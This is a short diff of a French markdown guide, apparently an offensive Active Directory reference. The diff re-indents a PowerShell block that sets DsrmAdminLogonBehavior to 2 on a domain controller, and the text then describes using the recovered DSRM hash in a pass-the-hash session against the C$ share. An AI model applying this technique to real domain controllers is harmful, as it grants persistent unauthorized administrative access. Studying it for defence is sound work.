@@ -16,9 +16,9 @@ $lsaPath = 'HKLM:\SYSTEM\CurrentControlSet\Control\Lsa'
 $current = Get-ItemProperty -Path $lsaPath -Name DsrmAdminLogonBehavior -ErrorAction SilentlyContinue
 
 if ($null -eq $current) {
-New-ItemProperty -Path $lsaPath -Name DsrmAdminLogonBehavior -Value 2 -PropertyType DWORD
+    New-ItemProperty -Path $lsaPath -Name DsrmAdminLogonBehavior -Value 2 -PropertyType DWORD
 } else {
-Set-ItemProperty -Path $lsaPath -Name DsrmAdminLogonBehavior -Value 2
+    Set-ItemProperty -Path $lsaPath -Name DsrmAdminLogonBehavior -Value 2
 }
 ```
 Le hash récupéré peut ensuite être utilisé dans une session pass-the-hash pour accéder à des ressources telles que le partage administratif `C$`. Pour ce compte local, utilisez le nom de l'ordinateur du contrôleur de domaine comme valeur de `/domain`:<sup>[[3]](#references)</sup>
